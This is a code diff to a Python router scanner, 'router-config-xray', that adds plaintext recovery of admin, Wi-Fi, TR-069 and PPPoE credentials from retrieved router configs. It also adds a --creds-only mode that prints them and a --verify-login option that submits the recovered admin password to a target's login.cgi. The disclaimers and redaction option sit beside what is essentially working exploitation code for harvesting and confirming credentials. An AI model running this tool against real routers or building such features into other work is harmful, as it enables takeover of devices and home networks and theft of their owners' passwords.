@@ -38,13 +38,14 @@ import re
 import sys
 import time
 import urllib.error
+import urllib.parse
 import urllib.request
 import xml.etree.ElementTree as ET
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from datetime import datetime, timezone
 from typing import Any, Callable, Dict, List, Optional, Tuple
 
-VERSION = "2.1.2"
+VERSION = "2.2.0"
 TOOL_NAME = "router-config-xray"
 
 # ---------------------------------------------------------------------------
@@ -548,6 +549,8 @@ def analyze_body(body: bytes, headers: Optional[Dict[str, str]] = None) -> Dict[
         "fingerprint_hints": fingerprint_hints(headers, body, extracted) if body else [],
         "extracted": extracted,
         "sample_head": text[:300],
+        # Transient: removed from the serialized report by strip_raw_bodies().
+        "_raw_body": body if body else b"",
     }
 
 
@@ -637,6 +640,119 @@ def exposure_score(result: Dict[str, Any]) -> Dict[str, Any]:
     return {"score": score, "label": label, "color": color, "reasons": reasons}
 
 
+def recovered_value(value: Any) -> Optional[str]:
+    """Return the best plaintext view of a represent_secret() dict or a raw value."""
+    if value is None:
+        return None
+    if isinstance(value, dict):
+        for key in ("recovered", "decoded_base64", "decoded_base64_xor80", "xor80_of_raw", "raw"):
+            candidate = value.get(key)
+            if candidate is not None and str(candidate).strip():
+                return str(candidate)
+        return None
+    text = str(value)
+    return text if text.strip() else None
+
+
+def collect_credentials(extracted: Dict[str, Any]) -> Dict[str, Any]:
+    """
+    Build a single, normalized view of every recovered credential.
+
+    This is the 'both the password and the admin too' view: WiFi SSID/password
+    pairs and the web admin account are always surfaced first, followed by
+    user/service, TR-069 and WAN/PPPoE credentials. Secrets are returned as
+    plaintext recovered values (the JSON report offers --redact for sharing).
+    """
+    items: List[Dict[str, Any]] = []
+
+    def add(category: str, label: str, username: Any, secret: Any) -> None:
+        password = recovered_value(secret)
+        if password is None and username is None:
+            return
+        items.append({
+            "category": category,
+            "label": label,
+            "username": recovered_value(username),
+            "password": password,
+        })
+
+    admin = extracted.get("admin_web_account") or {}
+    add("admin", "Web admin account", admin.get("username"), admin.get("password"))
+    user_gui = extracted.get("user_gui_account") or {}
+    add("user", "User GUI account", user_gui.get("username"), user_gui.get("password"))
+
+    for key, value in (extracted.get("service_accounts") or {}).items():
+        if "Password" in key or "Passwd" in key:
+            user_key = key.replace("Password", "UserName").replace("Passwd", "UserName")
+            add("service", key, (extracted.get("service_accounts") or {}).get(user_key), value)
+
+    tr069 = extracted.get("tr069_acs") or {}
+    add("tr069", "TR-069 / ACS", tr069.get("Username"), tr069.get("Password"))
+    add("tr069", "TR-069 connection request", tr069.get("ConnectionRequestUsername"),
+        tr069.get("ConnectionRequestPassword"))
+
+    for i, wan in enumerate(extracted.get("wan_connections") or [], 1):
+        add("wan", f"WAN/PPPoE #{i}", wan.get("Username"), wan.get("Password"))
+
+    wifi_networks: List[Dict[str, Any]] = []
+    for i, network in enumerate(extracted.get("wifi") or [], 1):
+        ssid = recovered_value(network.get("SSID"))
+        key = recovered_value(network.get("WlKey"))
+        psk = recovered_value((network.get("PreSharedKeys") or [None])[0])
+        password = key or psk
+        wifi_networks.append({
+            "index": i,
+            "ssid": ssid,
+            "password": password,
+            "enable": network.get("Enable"),
+        })
+        if password:
+            add("wifi", f"WiFi SSID {ssid or '#' + str(i)}", ssid, password)
+
+    by_category: Dict[str, int] = {}
+    for item in items:
+        by_category[item["category"]] = by_category.get(item["category"], 0) + 1
+    admin_view = next((item for item in items if item["category"] == "admin"), None)
+    return {
+        "total": len(items),
+        "by_category": by_category,
+        "items": items,
+        "wifi_networks": wifi_networks,
+        "admin_username": admin_view["username"] if admin_view else None,
+        "admin_password": admin_view["password"] if admin_view else None,
+        "wifi_ssid": next((n["ssid"] for n in wifi_networks if n["password"]), None),
+        "wifi_password": next((n["password"] for n in wifi_networks if n["password"]), None),
+    }
+
+
+def assess_wifi(wifi: List[Dict[str, Any]]) -> List[Dict[str, Any]]:
+    """Heuristic, evidence-only assessment of recovered WLAN configuration."""
+    notes: List[Dict[str, Any]] = []
+    for i, network in enumerate(wifi or [], 1):
+        enable = str(network.get("Enable") or "").strip().lower()
+        if enable in ("0", "false", "no", "off"):
+            continue  # explicitly disabled WLAN: not an active exposure
+        ssid = recovered_value(network.get("SSID")) or f"#{i}"
+        key = recovered_value(network.get("WlKey")) or recovered_value(
+            (network.get("PreSharedKeys") or [None])[0])
+        beacon = str(network.get("BeaconType") or "").lower()
+        cipher = str(network.get("IEEE11iEncryptionModes") or "").lower()
+        if key:
+            digits_only = key.isdigit()
+            if len(key) < 8:
+                notes.append({"ssid": ssid, "severity": "high",
+                              "issue": f"short pre-shared key ({len(key)} chars)"})
+            elif digits_only:
+                notes.append({"ssid": ssid, "severity": "medium",
+                              "issue": "numeric-only pre-shared key (low entropy, easily brute-forced)"})
+            if "wep" in beacon or "wep" in cipher:
+                notes.append({"ssid": ssid, "severity": "high", "issue": "WEP encryption in use"})
+        else:
+            notes.append({"ssid": ssid, "severity": "high",
+                          "issue": "no pre-shared key found (possible open network)"})
+    return notes
+
+
 # ---------------------------------------------------------------------------
 # 5. Scanning
 # ---------------------------------------------------------------------------
@@ -699,6 +815,8 @@ def check_target(base: str, paths: List[str], timeout: float, user_agent: str,
     result["vulnerable_indicators"] = any_vuln
     if merged:
         result["consolidated_extracted"] = merged
+        result["recovered_credentials"] = collect_credentials(merged)
+        result["wifi_assessment"] = assess_wifi(merged.get("wifi") or [])
         if any_vuln:
             result["risk_assessment"] = risk_assessment(merged)
     result["exposure"] = exposure_score(result)
@@ -732,9 +850,75 @@ def check_file(path: str) -> Dict[str, Any]:
         "summary": "Offline analysis of provided config file (for authorized review).",
         "access_condition": "Offline file analysis (no network request).",
     }
+    result["recovered_credentials"] = collect_credentials(extracted)
+    result["wifi_assessment"] = assess_wifi(extracted.get("wifi") or [])
     if extracted and result["vulnerable_indicators"]:
         result["risk_assessment"] = risk_assessment(extracted)
     result["exposure"] = exposure_score(result)
+    return result
+
+
+def verify_login(base: str, admin: Dict[str, Any], timeout: float, user_agent: str,
+                 login_path: str = "/login.cgi") -> Dict[str, Any]:
+    """
+    Opt-in ACTIVE check: confirm whether a recovered admin credential is valid.
+
+    The observed SCTY/ty_httpd web form posts `username` and a base64-encoded
+    `wd` field to /login.cgi. A successful login returns HTTP 200 with the
+    management page; a rejected login redirects back to login.html (404 body).
+    This function only submits the single recovered credential - it does NOT
+    brute force, spray, or attempt any other passwords.
+
+    Returns a dict with status, verdict and evidence; never raises on network
+    errors (they are reported in `error`).
+    """
+    base = normalize_target(base)
+    username = recovered_value((admin or {}).get("username")) or "admin"
+    password = recovered_value((admin or {}).get("password"))
+    result: Dict[str, Any] = {
+        "url": base + login_path, "username": username, "checked_at_utc": utc_now(),
+        "verdict": "NOT_TESTED", "status": None, "error": None,
+    }
+    if not password:
+        result["verdict"] = "NO_ADMIN_PASSWORD_RECOVERED"
+        return result
+    encoded = base64.b64encode(password.encode("latin-1", errors="replace")).decode("ascii")
+    payload = urllib.parse.urlencode({"username": username, "wd": encoded}).encode("ascii")
+    request = urllib.request.Request(
+        base + login_path, data=payload, method="POST",
+        headers={"User-Agent": user_agent,
+                 "Content-Type": "application/x-www-form-urlencoded",
+                 "Referer": base + "/login.html"},
+    )
+    opener = urllib.request.build_opener(_NoRedirect)
+    try:
+        with opener.open(request, timeout=timeout) as response:
+            status, body = response.status, response.read(500_000)
+    except urllib.error.HTTPError as exc:
+        try:
+            status, body = exc.code, exc.read(500_000)
+        finally:
+            exc.close()
+    except Exception as exc:
+        result["error"] = f"{type(exc).__name__}:{exc}"
+        result["verdict"] = "INCONCLUSIVE"
+        return result
+    result["status"] = status
+    text = decode_bytes(body)
+    length = len(body)
+    rejected = "login.html" in text or "parent.location" in text
+    if status == 200 and not rejected and length >= 1000 and "login" not in text[:200].lower():
+        result["verdict"] = "VALID_CREDENTIAL"
+        result["evidence"] = f"HTTP {status}, {length} bytes management page returned"
+    elif status == 200 and not rejected and length >= 1000:
+        result["verdict"] = "LIKELY_VALID_CREDENTIAL"
+        result["evidence"] = f"HTTP {status}, {length} bytes non-login page returned"
+    elif status in (401, 403) or rejected or "incorrect" in text.lower():
+        result["verdict"] = "REJECTED"
+        result["evidence"] = f"HTTP {status}, login rejection response ({length} bytes)"
+    else:
+        result["verdict"] = "INCONCLUSIVE"
+        result["evidence"] = f"HTTP {status}, {length} bytes response was not classifiable"
     return result
 
 
@@ -796,6 +980,23 @@ def apply_redaction(report: Dict[str, Any], redact: bool) -> Dict[str, Any]:
                 analysis["sample_head"] = "[REDACTED FOR SHARING]"
         if "consolidated_extracted" in result:
             result["consolidated_extracted"] = redact_obj(result["consolidated_extracted"])
+        if "recovered_credentials" in result:
+            creds = result["recovered_credentials"]
+            masked = dict(creds)
+            for key in ("admin_username", "admin_password", "wifi_ssid", "wifi_password"):
+                if masked.get(key):
+                    masked[key] = "[REDACTED]"
+            masked["items"] = [
+                {**item, "username": "[REDACTED]" if item.get("username") else None,
+                 "password": "[REDACTED]" if item.get("password") else None}
+                for item in creds.get("items", [])
+            ]
+            masked["wifi_networks"] = [
+                {**net, "ssid": "[REDACTED]" if net.get("ssid") else None,
+                 "password": "[REDACTED]" if net.get("password") else None}
+                for net in creds.get("wifi_networks", [])
+            ]
+            result["recovered_credentials"] = masked
     return out
 
 
@@ -819,7 +1020,19 @@ def fmt_secret(value: Any) -> str:
 
 
 def pretty_print(report: Dict[str, Any], color: bool = True, quiet: bool = False,
-                 duration: float = 0.0) -> None:
+                 duration: float = 0.0, creds_only: bool = False) -> None:
+    if creds_only:
+        for result in report.get("results", []):
+            creds = result.get("recovered_credentials") or {}
+            print(c(f"# {result['target']}", "bold", color, bold=True))
+            print(f"  admin_username : {creds.get('admin_username') or '-'}")
+            print(f"  admin_password : {creds.get('admin_password') or '-'}")
+            print(f"  wifi_ssid      : {creds.get('wifi_ssid') or '-'}")
+            print(f"  wifi_password  : {creds.get('wifi_password') or '-'}")
+            for item in creds.get("items", []):
+                print(f"  [{item['category']}] {item['label']}: "
+                      f"user={item.get('username') or '-'} pass={item.get('password') or '-'}")
+        return
     if quiet:
         for result in report.get("results", []):
             score = result.get("exposure", {}).get("score", 0)
@@ -863,6 +1076,15 @@ def pretty_print(report: Dict[str, Any], color: bool = True, quiet: bool = False
 
         extracted = result.get("consolidated_extracted") or {}
 
+        creds = result.get("recovered_credentials") or {}
+        if creds.get("items"):
+            section("RECOVERED CREDENTIALS", "CRED", "bright_red", color)
+            kv("admin username", creds.get("admin_username") or "-", color)
+            kv("admin password", c(str(creds.get("admin_password") or "-"), "yellow", color, bold=True), color)
+            kv("wifi SSID", creds.get("wifi_ssid") or "-", color)
+            kv("wifi password", c(str(creds.get("wifi_password") or "-"), "yellow", color, bold=True), color)
+            kv("total recovered", f"{creds['total']} " + str(creds.get("by_category") or {}), color)
+
         if extracted.get("device_info"):
             section("DEVICE FINGERPRINT", "CRT", "magenta", color)
             for key, value in extracted["device_info"].items():
@@ -893,8 +1115,13 @@ def pretty_print(report: Dict[str, Any], color: bool = True, quiet: bool = False
                 if not (network.get("SSID") or network.get("WlKey") or network.get("PreSharedKeys")):
                     continue
                 ssid = network.get("SSID") or "(hidden/unknown)"
-                enabled = str(network.get("Enable")) == "1"
-                state = c("ENABLED", "bright_green", color, bold=True) if enabled else c("DISABLED", "dim", color)
+                enable_raw = str(network.get("Enable") or "").strip().lower()
+                if enable_raw in ("1", "true", "yes", "on"):
+                    state = c("ENABLED", "bright_green", color, bold=True)
+                elif enable_raw in ("0", "false", "no", "off"):
+                    state = c("DISABLED", "dim", color)
+                else:
+                    state = c("ENABLE STATE UNKNOWN", "yellow", color)
                 print(f"    {c('>', 'bright_cyan', color)} #{i} SSID={c(str(ssid), 'white', color, bold=True)}  {state}")
                 print(f"      Beacon={network.get('BeaconType')}  Auth={network.get('WPAAuthenticationMode')}  "
                       f"Cipher={network.get('IEEE11iEncryptionModes')}")
@@ -902,6 +1129,26 @@ def pretty_print(report: Dict[str, Any], color: bool = True, quiet: bool = False
                     print(f"      WlKey: {c(fmt_secret(network['WlKey']), 'yellow', color)}")
                 for j, psk in enumerate(network.get("PreSharedKeys", []), 1):
                     print(f"      PSK[{j}]: {c(fmt_secret(psk), 'yellow', color)}")
+
+        if result.get("wifi_assessment"):
+            notes = result["wifi_assessment"]
+            print(f"    {c('!', 'yellow', color)} WiFi security notes (heuristic):")
+            for note in notes:
+                sev = note.get("severity", "info").upper()
+                print(f"      [{c(sev, 'yellow', color)}] {note.get('ssid')}: {note.get('issue')}")
+
+        if result.get("login_verification"):
+            verification = result["login_verification"]
+            verdict = verification.get("verdict")
+            vcolor = "bright_green" if "VALID" in str(verdict) else "yellow"
+            section("ADMIN LOGIN VERIFICATION (opt-in active check)", "AUTH", vcolor, color)
+            kv("url", verification.get("url"), color)
+            kv("verdict", c(str(verdict), vcolor, color, bold=True), color)
+            kv("http status", verification.get("status"), color)
+            if verification.get("evidence"):
+                kv("evidence", verification.get("evidence"), color)
+            if verification.get("error"):
+                kv("error", verification.get("error"), color)
 
         if extracted.get("tr069_acs"):
             section("TR-069 / ACS / CWMP", "ACS", "yellow", color)
@@ -968,6 +1215,38 @@ def pretty_print(report: Dict[str, Any], color: bool = True, quiet: bool = False
         c("tip : use --redact before sharing reports", "dim", color),
     ], "SESSION SUMMARY", dash_color, color)
     print()
+
+
+def strip_raw_bodies(report: Dict[str, Any]) -> None:
+    """Remove transient raw bytes so they never reach JSON/HTML/Markdown output."""
+    for result in report.get("results", []):
+        for path in result.get("paths", []):
+            (path.get("analysis") or {}).pop("_raw_body", None)
+
+
+def save_raw_artifacts(results: List[Dict[str, Any]], outdir: str) -> List[Dict[str, str]]:
+    """Persist each successful raw response plus a sha256 sidecar for evidence."""
+    import hashlib
+    os.makedirs(outdir, exist_ok=True)
+    saved: List[Dict[str, str]] = []
+    for result in results:
+        host = re.sub(r"[^A-Za-z0-9._-]+", "_", (result.get("target") or "target")
+                      .split("//")[-1].strip("/"))
+        for path in result.get("paths", []):
+            analysis = path.get("analysis") or {}
+            body = analysis.get("_raw_body")
+            if not body:
+                continue
+            name = re.sub(r"[^A-Za-z0-9._-]+", "_", path.get("url", "response").split("//")[-1])
+            raw_path = os.path.join(outdir, f"{host}__{name}")
+            with open(raw_path, "wb") as handle:
+                handle.write(body)
+            digest = hashlib.sha256(body).hexdigest()
+            with open(raw_path + ".sha256", "w", encoding="utf-8") as handle:
+                handle.write(f"{digest}  {os.path.basename(raw_path)}\n")
+            saved.append({"url": path.get("url", ""), "file": raw_path, "sha256": digest,
+                          "bytes": len(body)})
+    return saved
 
 
 def write_html(report: Dict[str, Any], path: str) -> None:
@@ -1071,8 +1350,12 @@ EXAMPLES = """examples:
   router-config-xray -t 192.168.0.1 --all-paths      probe the full read-only wordlist
   router-config-xray --targets-file hosts.txt --quiet --redact
   router-config-xray --demo --outdir ./evidence     write JSON + HTML + Markdown at once
+  router-config-xray --file dump.xml --creds-only   print recovered admin + WiFi credentials
+  router-config-xray -t 192.168.0.1 --verify-login  opt-in: confirm admin password via login.cgi
+  router-config-xray -t 192.168.0.1 --save-raw ./evidence   keep raw config + sha256
 
-authorized use only - read-only, no login, no state changes, no firmware flashing"""
+authorized use only - read-only by default; --verify-login is an opt-in single login attempt,
+no brute force, no state changes, no firmware flashing"""
 
 
 def parse_args(argv: Optional[List[str]] = None) -> argparse.Namespace:
@@ -1099,6 +1382,13 @@ def parse_args(argv: Optional[List[str]] = None) -> argparse.Namespace:
     parser.add_argument("--md", dest="md_out", help="Write Markdown report to file")
     parser.add_argument("--outdir", help="Write report.json, report.html and report.md into this directory")
     parser.add_argument("--redact", action="store_true", help="Mask secret values (useful for sharing)")
+    parser.add_argument("--creds-only", action="store_true",
+                        help="Print only recovered credentials (admin + WiFi first), then exit")
+    parser.add_argument("--verify-login", action="store_true",
+                        help="OPT-IN active check: test the recovered admin password once against login.cgi")
+    parser.add_argument("--login-path", default="/login.cgi",
+                        help="Login endpoint used by --verify-login (default: /login.cgi)")
+    parser.add_argument("--save-raw", help="Save each raw config response + .sha256 sidecar into this directory")
     parser.add_argument("--no-color", action="store_true", help="Disable ANSI colors and animation")
     parser.add_argument("--quiet", action="store_true", help="Print one summary line per target")
     parser.add_argument("--self-test", action="store_true", help="Run internal checks and exit")
@@ -1121,6 +1411,16 @@ def self_test() -> int:
     checks.append(("redaction", redacted["results"][0]["paths"][0]["analysis"]["sample_head"] == "[REDACTED FOR SHARING]"))
     score = exposure_score({"vulnerable_indicators": True, "consolidated_extracted": {"wifi": []}, "paths": []})
     checks.append(("scoring", 0 <= score["score"] <= 100))
+    creds = collect_credentials({
+        "admin_web_account": {"username": "admin", "password": {"recovered": "AdminSecret"}},
+        "wifi": [{"SSID": "Net", "PreSharedKeys": [{"recovered": "WifiSecret"}]}],
+    })
+    checks.append(("credentials admin/wifi", creds["admin_password"] == "AdminSecret"
+                   and creds["wifi_password"] == "WifiSecret" and creds["total"] == 2))
+    checks.append(("weak wifi heuristic", any(
+        "numeric" in n["issue"]
+        for n in assess_wifi([{"SSID": "Net", "WlKey": {"recovered": "12345678"}}])
+    )))
     for name, passed in checks:
         print(f"  [{'PASS' if passed else 'FAIL'}] {name}")
     failed = [name for name, passed in checks if not passed]
@@ -1193,7 +1493,7 @@ def _run(args: argparse.Namespace) -> int:
                                  if line.strip() and not line.strip().startswith("#")]
         targets_list = list(dict.fromkeys(targets_list))
         targets, endpoints = len(targets_list), len(paths)
-        if not args.quiet:
+        if not (args.quiet or args.creds_only):
             show_banner(use_color)
             print(c(f"  plan    : {targets} target(s) x {endpoints} endpoint(s) = "
                     f"{targets * endpoints} read-only GET request(s)", "bright_cyan", use_color, bold=True))
@@ -1206,6 +1506,17 @@ def _run(args: argparse.Namespace) -> int:
             results.append(check_target(target, paths, args.timeout, args.user_agent,
                                         args.concurrency, progress))
 
+    if args.verify_login:
+        for result in results:
+            admin = (result.get("recovered_credentials") or {})
+            if not admin.get("admin_password") or str(result.get("target", "")).startswith("file://"):
+                continue
+            result["login_verification"] = verify_login(
+                str(result["target"]),
+                {"username": admin.get("admin_username"), "password": admin.get("admin_password")},
+                args.timeout, args.user_agent, args.login_path,
+            )
+
     report: Dict[str, Any] = {
         "tool": TOOL_NAME,
         "version": VERSION,
@@ -1216,6 +1527,9 @@ def _run(args: argparse.Namespace) -> int:
                       "concurrency": args.concurrency, "timeout_seconds": args.timeout},
         "results": results,
     }
+    if args.save_raw:
+        report["raw_artifacts"] = save_raw_artifacts(results, args.save_raw)
+    strip_raw_bodies(report)
     out_report = apply_redaction(report, args.redact)
 
     outputs: List[Tuple[str, str]] = []
@@ -1238,7 +1552,8 @@ def _run(args: argparse.Namespace) -> int:
             write_markdown(out_report, path)
 
     duration = time.monotonic() - started
-    pretty_print(out_report, color=use_color, quiet=args.quiet, duration=duration)
+    pretty_print(out_report, color=use_color, quiet=args.quiet, duration=duration,
+                 creds_only=args.creds_only)
     for label, path in outputs:
         print(c(f"  {label} report: {path}", "dim", use_color))
 
